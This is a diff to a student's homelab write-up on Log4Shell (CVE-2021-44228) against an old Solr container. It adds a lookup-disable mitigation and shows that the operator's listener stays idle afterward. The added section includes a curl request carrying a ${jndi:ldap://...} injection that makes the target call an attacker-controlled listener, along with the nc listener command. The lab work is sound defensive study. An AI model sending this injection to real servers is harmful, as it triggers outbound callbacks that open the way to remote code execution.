@@ -4,7 +4,7 @@ Isolated Docker lab: two Ubuntu workstations, a Kali operator, and a known-vulne
 
 **Authorized homelab only.** This is not a scan of, or an attack against, any system I do not own.
 
-This write-up stops at **callback evidence** for [CVE-2021-44228](https://nvd.nist.gov/vuln/detail/CVE-2021-44228) (Log4Shell). It does not demonstrate remote code execution.
+This write-up covers **callback evidence** for [CVE-2021-44228](https://nvd.nist.gov/vuln/detail/CVE-2021-44228) (Log4Shell), then a **lookup-disable mitigation** so the Kali listener gets no callback. It does not demonstrate remote code execution.
 
 ---
 
@@ -169,13 +169,68 @@ OWASP name for the same idea: **vulnerable and outdated components** (A06:2021).
 
 ---
 
+## Mitigation
+
+Two ways to protect Log4j:
+
+1. **Upgrade** the library to a patched release (ideal).
+2. Set a **flag** that turns off the JNDI lookup feature.
+
+Option 1 is the real fix. During the Log4Shell incident, newer Log4j builds did not exist yet, so teams used **mitigations**: a defensive setting that makes the attack much harder or stops it while you wait for a patch.
+
+This lab uses option 2 on the **same** `vulhub/solr:8.11.0` image. The image is still old; the guestbook is told **not to call numbers** it finds in the text.
+
+```bash
+docker stop solr-lab
+docker rm solr-lab
+
+docker run -d --name solr-lab-patch -p 8983:8983 \
+  -e LOG4J_FORMAT_MSG_NO_LOOKUPS=true \
+  vulhub/solr:8.11.0
+
+docker inspect -f '{{range.NetworkSettings.Networks}}{{.IPAddress}}{{end}}' solr-lab-patch
+```
+
+Inspect **after** the new container is running. Recreate assigns a new IP; `TARGET` must be that address, not the old `172.17.0.2`.
+
+`-e LOG4J_FORMAT_MSG_NO_LOOKUPS=true` is the Log4j 2.10–2.14.1 environment switch: **do not interpret `${jndi:...}` lookups**. Same setting can be baked into a Solr image instead of passing `-e` every run:
+
+```dockerfile
+FROM vulhub/solr:8.11.0
+ENV LOG4J_FORMAT_MSG_NO_LOOKUPS=true
+```
+
+Build and run that image as `solr-lab-patch`. It must be the **Solr** Dockerfile, not Kali or Ubuntu. `-e` is the incident hotfix (no rebuild); `ENV` in the image is the durable copy of the same flag.
+
+From Kali, same listener and same shape of request, new Solr IP:
+
+```bash
+TARGET=<solr-lab-patch-ip>
+KALI=<kali-ip>
+
+curl -g -v "http://$TARGET:8983/solr/admin/cores?foo=\${jndi:ldap://$KALI:1389/x}"
+```
+
+After the same `curl`, Kali’s listener stayed idle — no second line, no peer IP:
+
+```text
+┌──(root㉿5d623fd562d7)-[/]
+└─# nc -lvnp 1389
+listening on [any] 1389 ...
+```
+
+Before mitigation, `nc` printed `connect to ... from ... 172.17.0.2`. Here it never leaves `listening`. Solr did not place the LDAP call, so nothing returned to port 1389. HTTP can still be **200** (the receipt). The shop answers at the counter; the guestbook no longer dials.
+
+---
+
 ## Skills
 
-- Custom linux images (Ubuntu, Kali), named containers, established isolated networks between different containers. (default `bridge` vs `h1-sandbox`)
+- Custom Kali image, named containers, default `bridge` vs `h1-sandbox`
 - Callback evidence vs a healthy HTTP 200
 - Log4Shell as a **transitive** Log4j CVE, not a direct Solr bug and not proven RCE
+- Mitigation with `LOG4J_FORMAT_MSG_NO_LOOKUPS` vs waiting for a library upgrade
 
 ## Author
 
 **Eric Lee** · cybersecurity student  
-University of Arkansas-Pulaski Technical College
+University of Arkansas-Pulaski Technical College 26'
